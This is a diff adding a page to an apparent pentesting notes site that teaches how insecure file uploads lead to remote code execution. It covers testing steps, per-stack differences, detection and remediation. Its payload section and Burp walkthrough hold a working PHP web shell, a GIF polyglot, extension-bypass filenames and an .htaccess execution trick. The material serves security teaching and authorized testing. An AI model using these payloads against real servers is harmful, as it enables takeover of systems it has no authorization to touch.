@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<script>(function(){try{var t=localStorage.getItem("vapt_theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t);}catch(e){}})();</script>
+<title>Insecure File Upload — VAPT_Notes</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A//www.w3.org/2000/svg%22%20viewBox%3D%220%200%2024%2024%22%3E%3Crect%20width%3D%2224%22%20height%3D%2224%22%20rx%3D%225%22%20fill%3D%22%230c0f16%22/%3E%3Cpath%20d%3D%22M12%203l7%203v5c0%205-3.2%208.5-7%2010-3.8-1.5-7-5-7-10V6z%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3Cpath%20d%3D%22M9%2012l2%202%204-4%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3C/svg%3E" />
+<link rel="stylesheet" href="../../css/style.css" />
+</head>
+<body>
+  <div class="app-shell">
+    <button type="button" class="sidebar-toggle" id="sidebar-toggle-btn">&#9776; Menu</button>
+    <div class="sidebar-backdrop" id="sidebar-backdrop"></div>
+    <aside class="sidebar" id="sidebar-mount"></aside>
+
+    <main class="content">
+      <h1>Insecure File Upload <span class="status-badge full">FULL</span></h1>
+      <p class="page-meta">
+        <span class="category-chip">File Upload &amp; Deserialization</span>
+        Last updated: 2026-11-29
+        <span class="meta-badges"><span class="badge sev-critical"><svg class="icon"><use href="#icon-danger"></use></svg><span class="badge-label">Severity:</span> Critical</span><span class="badge diff-intermediate"><svg class="icon"><use href="#icon-difficulty"></use></svg><span class="badge-label">Difficulty:</span> Intermediate</span></span>
+      </p>
+      <aside class="simple-box">
+        <div class="simple-box-head"><svg class="icon"><use href="#icon-tip"></use></svg> In simple words</div>
+        <p class="simple-def">Insecure file upload means a site accepts a dangerous file, such as a hidden program, when it expected a harmless picture.</p>
+        <div class="simple-grid">
+          <div class="simple-card analogy"><span class="simple-label">Think of it like...</span><p>A mailroom that takes any parcel without opening it. One parcel is labeled "book" but really holds a tool for breaking in.</p></div>
+          <div class="simple-card example"><span class="simple-label">Real-life example</span><p>A profile page accepts a file named photo.php. It is really a small program. The attacker opens it and now controls the server.</p></div>
+          <div class="simple-card impact"><span class="simple-label">What can go wrong</span><p>Attackers can run commands on the server and take it over.</p></div>
+        </div>
+      </aside>
+
+      <section class="section">
+        <h2>How the Attack Happens</h2>
+        <ol class="flow">
+          <li class="flow-step who-attacker"><span class="flow-who">1. Attacker</span><span class="flow-what">Uploads a file that looks harmless.</span></li>
+          <li class="flow-step who-app"><span class="flow-who">2. Website</span><span class="flow-what">Stores it without checking what is inside.</span></li>
+          <li class="flow-step who-attacker"><span class="flow-who">3. Attacker</span><span class="flow-what">Opens the file's web address.</span></li>
+          <li class="flow-step who-safe"><span class="flow-who">4. Result</span><span class="flow-what">The server runs the attacker's code.</span></li>
+        </ol>
+      </section>
+
+      <div class="quick-ref">
+        <div class="quick-ref-title"><svg class="icon"><use href="#icon-key"></use></svg> Remember These 4 Things</div>
+        <ul><li><svg class="icon"><use href="#icon-tip"></use></svg><span>A bad upload lets an attacker plant a file the server will later run.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Checking only the file name is weak. Attackers rename files to trick it.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Two things matter most: can the file run, and can the attacker reach it.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Even picture files can be dangerous if they hide code inside.</span></li></ul>
+      </div>
+
+
+      <section class="section">
+        <h2>Explanation</h2>
+        <p>
+          Insecure file upload is when a site accepts a file from a user
+          without checking it properly. It does not check the real file type,
+          what is inside it, its name, or where it gets saved.
+        </p>
+        <p>
+          Because of this, an attacker can upload a bad file. The worst case is
+          a small program the server later runs. That is called remote code
+          execution, or RCE. It means the attacker can run commands on the server.
+        </p>
+      </section>
+        <div class="callout danger">
+          <svg class="icon"><use href="#icon-danger"></use></svg>
+          <div class="callout-body"><span class="callout-title">Where the file lands matters most</span><p>An upload bug is only as dangerous as where the file ends up. Ask two questions. Is the upload folder inside the public website? Will the server run files there based on their extension, no matter what type the file claims to be?</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>How It Works</h2>
+        <p>
+          Weak checks often only look at the file name, or trust the
+          <code>Content-Type</code> label the browser sends. The attacker controls
+          both of those, so they are easy to fake.
+        </p>
+        <p>Common tricks attackers use:</p>
+        <ul>
+          <li>Extensions the blocklist forgot, like <code>.phtml</code> or <code>.phar</code></li>
+          <li>Double extensions, like <code>shell.jpg.php</code></li>
+          <li>A null byte that cuts the name short on old servers</li>
+          <li>A file with a real image header but hidden code inside (a polyglot file)</li>
+          <li>Saving the file somewhere the public can reach it over the web</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Step-by-Step: How To Test For It</h2>
+        <ol class="workflow-steps">
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Find every upload feature</span>
+              <p>List every place the app lets you send a file. Look for a profile picture, a support ticket attachment, a bulk import, a chat file, or a hidden "logo" field. Each one is usually checked by separate code. One safe upload spot does not mean another one is safe too.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check what is actually tested</span>
+              <p>Send a harmless file first. Then find out what check runs. It could be the extension, the <code>Content-Type</code> label (easy to edit in Burp), the real file content, or nothing at all. What you try next depends on what is missing.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Try a double extension or a renamed web shell</span>
+              <p>Upload <code>shell.php.jpg</code>. Or rename a web shell file to an allowed extension, like <code>.jpg</code>, but keep the <code>Content-Type</code> label set to an image. Watch which one the server trusts: the file name, or the label.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Find the storage path and check if it runs scripts</span>
+              <p>Find out exactly where the file is saved. Check the upload reply, guess a <code>/uploads/</code> path, or brute-force folder names. Then check two things: can you reach that path over the web, and does the server run scripts there? Both together turn a simple upload into running code on the server.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">If it will not run, look for other weak spots</span>
+              <p>Not every upload bug lets you run code. Check if an uploaded SVG file shows on the page (this can hide a script). Check if a ZIP file gets unpacked on the server (a filename with <code>../</code> can escape the folder). Check if a photo-resizing tool can itself be tricked into running code.</p>
+            </div>
+          </li>
+        </ol>
+      </section>
+
+      <section class="section">
+        <h2>Example Payloads</h2>
+        <div class="code-block">
+          <div class="code-block-header"><span>Minimal PHP webshell (for authorized upload testing only)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>&lt;?php system($_GET['cmd']); ?&gt;</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>Double extension bypass filenames</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>shell.php.jpg
+shell.phtml
+shell.pHp
+shell.php%00.jpg</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>GIF polyglot header (prefix to bypass magic-byte checks)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>GIF89a;
+&lt;?php system($_GET['cmd']); ?&gt;</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>.htaccess upload to re-enable execution on a restricted dir</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>AddType application/x-httpd-php .jpg</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>ffuf upload-path brute force (combine with Workspace generator)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>ffuf -u &lt;TARGET_URL&gt;/uploads/FUZZ -w /usr/share/wordlists/&lt;WORDLIST&gt;.txt -mc 200</code></pre>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Burp Suite Walkthrough: Uploading and Executing a Web Shell</h2>
+        <p>This avatar upload trusts the <code>Content-Type</code> label, not the real file. First, the attacker uploads a PHP file disguised as a JPEG.</p>
+        <div class="burp-walkthrough">
+          <div>
+            <div class="burp-panel-header is-request"><svg class="icon"><use href="#icon-request"></use></svg> Request #1 — uploading the disguised web shell (as attacker)</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw request</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>POST /api/account/avatar HTTP/1.1
+Host: shop.example.com
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundary7MA4YWxk
+Content-Length: 243
+Cookie: session_id=validusersession
+
+------WebKitFormBoundary7MA4YWxk
+Content-Disposition: form-data; name="avatar"; filename="shell.php"
+Content-Type: image/jpeg
+
+&lt;?php system($_GET['cmd']); ?&gt;
+------WebKitFormBoundary7MA4YWxk--</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">Content-Type: image/jpeg</span><span class="bwhat">The browser sends this label. It says nothing about the real file. The attacker can change it in Burp with no real image needed. A server that trusts this label alone has already lost.</span></li>
+              <li><span class="bkey">filename="shell.php"</span><span class="bwhat">Now there are two claims about the file: the label says image, the name says <code>.php</code> (a type the server can run). A weak check only looks at one of the two.</span></li>
+              <li><span class="bkey">the file body</span><span class="bwhat">This is plain PHP code, sent as if it were an image. If the server saves these bytes under a name ending in <code>.php</code>, it has kept a real script, not a photo.</span></li>
+            </ul>
+          </div>
+          <div>
+            <div class="burp-panel-header is-response"><svg class="icon"><use href="#icon-response"></use></svg> Request #2 — the attacker opens /uploads/avatars/shell.php?cmd=id directly</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw response</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>HTTP/1.1 200 OK
+Content-Type: text/html; charset=UTF-8
+Content-Length: 42
+
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">Content-Type: text/html</span><span class="bwhat">A real stored photo would come back as <code>image/jpeg</code> with image data. Getting HTML text back from <code>shell.php</code> is the first sign the server ran it as code, not an image.</span></li>
+              <li><span class="bkey">the response body</span><span class="bwhat">This is the live output of the <code>id</code> command, run through <code>$_GET['cmd']</code> inside the file. This is not a broken image or an error page. Only a running script produces this. That is the proof: the file does not just sit there, it actually runs.</span></li>
+            </ul>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Different On Different Tech Stacks</h2>
+        <div class="stack-grid">
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> PHP (generic)</div>
+            <p>The classic bug: <code>move_uploaded_file()</code> paired with only an extension check, or trust in <code>$_FILES['file']['type']</code>. The attacker fully controls that value. If the upload folder sits inside the public site and can run scripts, this leads straight to running code on the server.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Node.js (Express/Multer)</div>
+            <p>Node will not run an uploaded <code>.php</code> or <code>.jsp</code> file itself. So the classic "run code on the server" trick does not work directly. But Multer's <code>fileFilter</code> often only checks the file name, or skips checking at all. The upload folder is then served straight to the web. That usually leads to stored XSS instead, through an uploaded <code>.html</code> or <code>.svg</code> file.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Java (Spring)</div>
+            <p>Spring's <code>MultipartFile</code> handles the upload safely by default. The real risk is what the app's code does with the file name afterward. Building the save path with the raw file name, like <code>new File(uploadDir, file.getOriginalFilename())</code>, lets a name like <code>../../../etc/cron.d/x</code> escape the folder. This is a different bug than extension tricks.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> WordPress</div>
+            <p>Core's <code>wp_handle_upload()</code> already blocks executable extensions and checks the real file type. So core uploads are rarely the weak point. Look instead at upload fields added by plugins, such as Contact Form 7, WPForms, or membership document uploads. These often write their own weaker checks instead of using the core function.</p>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Detection Tips</h2>
+        <table class="detect-table">
+          <thead><tr><th>Technique</th><th>What to look for</th></tr></thead>
+          <tbody>
+            <tr><td>Extension fuzzing</td><td>Try many extensions the server might run, such as .php, .php5, .phtml, .asp, .aspx, .jsp.</td></tr>
+            <tr><td>Content-Type spoofing</td><td>Set <code>Content-Type: image/png</code> on a non-image file. See if the server accepts it.</td></tr>
+            <tr><td>Storage path discovery</td><td>Check the upload reply for the file path. If it is hidden, guess common upload folder names.</td></tr>
+            <tr><td>Automated</td><td>Use <code>nuclei -tags upload</code> or Burp's Upload Scanner extension.</td></tr>
+          </tbody>
+        </table>
+      </section>
+
+      <section class="section">
+        <h2>Common WAF/Filter Bypasses</h2>
+        <p>Attackers trick upload filters with tricks like these:</p>
+        <ul>
+          <li>Mixed-case extensions: <code>.PhP</code>, <code>.PHP5</code></li>
+          <li>Rare extensions the blocklist forgot: <code>.phar</code>, <code>.pht</code>, <code>.shtml</code></li>
+          <li>Extra characters, spaces, or null bytes after the extension (on old servers)</li>
+          <li>Faking the content type together with a polyglot file</li>
+          <li>Path traversal inside a ZIP file's internal file names</li>
+        </ul>
+      </section>
+        <div class="callout tip">
+          <svg class="icon"><use href="#icon-tip"></use></svg>
+          <div class="callout-body"><span class="callout-title">Check the real order of checks</span><p>Upload checks often run in steps: extension, then type label, then real content, then re-saving the file. Find that order first. A file might pass the extension check. But an image tool could still strip the hidden code later. So the attack may fail, even though the upload was "accepted".</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>Remediation Guidance</h2>
+        <ul>
+          <li>Check the real file content, not just the extension or label. Re-save images (for example, re-draw them) instead of trusting the file as-is.</li>
+          <li>Store uploads outside the public website, or in a folder that cannot run scripts. Serve files through a controlled handler.</li>
+          <li>Give every upload a new random file name. Never use the name the attacker chose.</li>
+          <li>Limit file size, and scan uploaded files for viruses or run them in a sandbox where you can.</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Reference Links</h2>
+        <ul class="ref-list">
+          <li><a href="https://owasp.org/www-community/vulnerabilities/Unrestricted_File_Upload" target="_blank" rel="noopener">OWASP — Unrestricted File Upload</a><span class="ref-source">OWASP</span></li>
+          <li><a href="https://portswigger.net/web-security/file-upload" target="_blank" rel="noopener">PortSwigger — File Upload Vulnerabilities Academy</a><span class="ref-source">PortSwigger</span></li>
+          <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2020-35489" target="_blank" rel="noopener">CVE-2020-35489 — Contact Form 7 (WordPress) unrestricted file upload leading to RCE</a><span class="ref-source">NVD</span></li>
+        </ul>
+      </section>
+      <section class="related-pages">
+        <h2><svg class="icon"><use href="#icon-link"></use></svg> Related Pages</h2>
+        <div class="related-grid"><a class="related-card" href="deserialization.html"><span>Insecure Deserialization</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="../cloud/docker.html"><span>Docker Misconfigurations</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="../api/rest-api-flaws.html"><span>REST API Flaws</span><svg class="icon"><use href="#icon-link"></use></svg></a></div>
+      </section>
+
+      <div class="mark-understood" data-page-id="file-upload">
+        <input type="checkbox" id="understood-check" />
+        <label for="understood-check">I've read this and understand how to test for insecure file upload.</label>
+      </div>
+
+    </main>
+  </div>
+
+  <script src="../../js/data.js"></script>
+  <script src="../../js/highlight.js"></script>
+  <script src="../../js/main.js"></script>
+  <script src="../../js/glossary.js"></script>
+</body>
+</html>
